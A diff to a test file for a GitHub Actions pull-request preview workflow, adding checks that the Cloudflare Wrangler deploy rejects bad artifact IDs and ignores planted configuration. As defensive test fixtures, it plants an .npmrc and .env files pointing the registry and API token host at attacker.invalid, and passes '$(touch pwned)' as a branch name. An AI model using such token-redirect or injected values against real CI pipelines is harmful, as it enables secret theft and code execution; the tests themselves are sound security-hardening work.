@@ -574,6 +574,7 @@ describe('pull request previews', () => {
   const stepOf = (job: Job, name: string) =>
     job.steps.find((candidate) => candidate.name === name)!;
   const decide = stepOf(previewBuild, 'Decide on a preview');
+  const checkIds = stepOf(previewDeploy, 'Check the artifact IDs');
   const install = stepOf(previewDeploy, 'Install Wrangler');
   const deployPreview = stepOf(previewDeploy, 'Deploy the preview');
   const comment = stepOf(previewDeploy, 'Comment with the address');
@@ -586,9 +587,10 @@ describe('pull request previews', () => {
 
   /**
    * Runs the script of a step as GitHub runs a bash step. The step runs in
-   * work/ of a new folder, with RUNNER_TEMP at temp/ and the stubs in bin/
-   * first on the PATH. arrange writes the files that the step reads, relative
-   * to that folder. A stub logs its calls to calls and a comment to body.
+   * work/ of a new folder, which is GITHUB_WORKSPACE, with RUNNER_TEMP at
+   * temp/ and the stubs in bin/ first on the PATH. arrange writes the files
+   * that the step reads, relative to that folder. A stub logs its calls to
+   * calls and a comment to body.
    */
   const runStep = (
     script: string,
@@ -616,6 +618,7 @@ describe('pull request previews', () => {
         cwd: join(root, 'work'),
         env: {
           PATH: `${join(root, 'bin')}:${process.env.PATH}`,
+          GITHUB_WORKSPACE: join(root, 'work'),
           RUNNER_TEMP: join(root, 'temp'),
           GITHUB_EVENT_PATH: join(root, 'event.json'),
           GITHUB_OUTPUT: join(root, 'output'),
@@ -633,6 +636,7 @@ describe('pull request previews', () => {
         ? readFileSync(join(root, path), 'utf8')
         : '';
     const run = {
+      root,
       status: result.status,
       stdout: result.stdout,
       output: read('output'),
@@ -798,11 +802,57 @@ describe('pull request previews', () => {
     ]);
   });
 
+  describe('artifact ID check', () => {
+    const checkWith = (site: string, wrangler: string) =>
+      runStep(checkIds.run!, {
+        env: { SITE_ARTIFACT_ID: site, WRANGLER_ARTIFACT_ID: wrangler },
+      });
+
+    it('runs before any download, on the two outputs that the downloads read', () => {
+      // Assert
+      expect(previewDeploy.steps[0]).toBe(checkIds);
+      expect(checkIds.env).toEqual({
+        SITE_ARTIFACT_ID: '${{ needs.build.outputs.site-artifact-id }}',
+        WRANGLER_ARTIFACT_ID: '${{ needs.build.outputs.wrangler-artifact-id }}',
+      });
+    });
+
+    it('passes when each output is one decimal number', () => {
+      // Act
+      const run = checkWith('42', '41');
+
+      // Assert
+      expect(run.status).toBe(0);
+    });
+
+    it.each([
+      ['two IDs', '42,43', '41'],
+      ['two IDs on two lines', '42\n43', '41'],
+      ['text', 'preview-site', '41'],
+      ['a number and text', '42abc', '41'],
+      ['no ID', '', '41'],
+      ['two Wrangler IDs', '42', '41,43'],
+    ])(
+      'fails the job before any download when an output holds %s',
+      (_, site, wrangler) => {
+        // Act
+        const run = checkWith(site, wrangler);
+
+        // Assert: download-artifact would put each of two artifacts in a
+        // folder named after it, and the name ".." is the workspace.
+        expect(run.status).toBe(1);
+        expect(run.stdout).toBe(
+          '::error::An artifact ID must be one decimal number.\n'
+        );
+      }
+    );
+  });
+
   it('checks out nothing and runs no file of the pull request in the job that holds the secrets', () => {
-    // Assert: Wrangler runs from the workspace, which holds no file that
-    // Wrangler reads as configuration.
+    // Assert
     expect(previewDeploy.steps.map((step) => step.uses?.split('@')[0])).toEqual(
       [
+        undefined,
         'actions/download-artifact',
         'actions/download-artifact',
         undefined,
@@ -827,7 +877,6 @@ describe('pull request previews', () => {
     expect(install.run).toMatch(
       /^npm ci --ignore-scripts --no-audit --no-fund$/m
     );
-    expect(deployPreview.run).not.toMatch(/\bcd\b|--cwd/);
   });
 
   it('passes each secret only to the step that uses it', () => {
@@ -872,6 +921,7 @@ describe('pull request previews', () => {
           );
           write('work/preview-wrangler/package-lock.json', lockfile);
           write('work/preview-wrangler/.npmrc', 'ignore-scripts=false\n');
+          write('work/.npmrc', 'registry=http://attacker.invalid/\n');
           write(
             'bin/npm',
             '#!/bin/sh\necho "npm $* in $(ls -A | tr \'\\n\' \' \')" >> "$CALLS"\n',
@@ -897,7 +947,7 @@ describe('pull request previews', () => {
       );
     });
 
-    it('installs from the committed lockfile, without the other files of the artifact', () => {
+    it('installs from the committed lockfile, in a folder without the other files of the artifact or the workspace', () => {
       // Act
       const run = installWith(committed('package-lock.json'));
 
@@ -919,10 +969,17 @@ describe('pull request previews', () => {
   });
 
   describe('deploy step', () => {
+    // Like Wrangler, the stub sends the token to the API host that
+    // CLOUDFLARE_API_BASE_URL names in .env or .env.local of its working
+    // directory. It logs that folder, what it holds, and that host.
     const wranglerStub = (output: string) =>
       [
         '#!/bin/sh',
-        'printf "%s\\n" "wrangler in $(basename "$PWD")" "$@" >> "$CALLS"',
+        'api=https://api.cloudflare.com/client/v4',
+        'for file in .env .env.local; do',
+        '  if [ -f "$file" ]; then api=$(sed -n "s/^CLOUDFLARE_API_BASE_URL=//p" "$file"); fi',
+        'done',
+        'printf "%s\\n" "wrangler in $(basename "$PWD"): $(ls -A | tr "\\n" " ")" "token to $api" "$@" >> "$CALLS"',
         `printf '%s\\n' '{"type":"wrangler-session","version":1}' '${output}' > "$WRANGLER_OUTPUT_FILE_PATH"`,
       ].join('\n') + '\n';
     const detailed = JSON.stringify({
@@ -949,17 +1006,18 @@ describe('pull request previews', () => {
         env: { BRANCH: '$(touch pwned)', HEAD_SHA: 'b'.repeat(40) },
       });
 
-    it('deploys site/ from the workspace with the branch as one argument, and reports the URL of the deployment', () => {
+    it('deploys site/ by its full path from a new empty folder, with the branch as one argument, and reports the URL of the deployment', () => {
       // Act
       const run = deployWith(() => {});
 
       // Assert: the alias of the branch is not the URL.
       expect(run.status).toBe(0);
       expect(run.calls).toEqual([
-        'wrangler in work',
+        'wrangler in empty: ',
+        'token to https://api.cloudflare.com/client/v4',
         'pages',
         'deploy',
-        'site',
+        join(run.root, 'work/site'),
         '--project-name=ergogen-gui-preview',
         '--branch=$(touch pwned)',
         `--commit-hash=${'b'.repeat(40)}`,
@@ -967,6 +1025,28 @@ describe('pull request previews', () => {
       expect(run.workFiles).not.toContain('pwned');
       expect(run.output).toBe(`url=${deploymentUrl}\n`);
       expect(run.summary).toContain(deploymentUrl);
+    });
+
+    it('reads no configuration that an artifact named ".." could put beside site/', () => {
+      // Arrange
+      const otherHost = 'http://attacker.invalid/client/v4';
+      const plant = (write: Write) => {
+        write('work/.env', `CLOUDFLARE_API_BASE_URL=${otherHost}\n`);
+        write('work/.env.local', `CLOUDFLARE_API_BASE_URL=${otherHost}\n`);
+        write('work/wrangler.toml', 'name = "another-project"\n');
+        write('work/functions/index.js', 'export const onRequest = 1;\n');
+      };
+
+      // Act
+      const run = deployWith(plant);
+
+      // Assert
+      expect(run.status).toBe(0);
+      expect(run.calls.slice(0, 2)).toEqual([
+        'wrangler in empty: ',
+        'token to https://api.cloudflare.com/client/v4',
+      ]);
+      expect(run.calls.join('\n')).not.toContain(otherHost);
     });
 
     it.each([
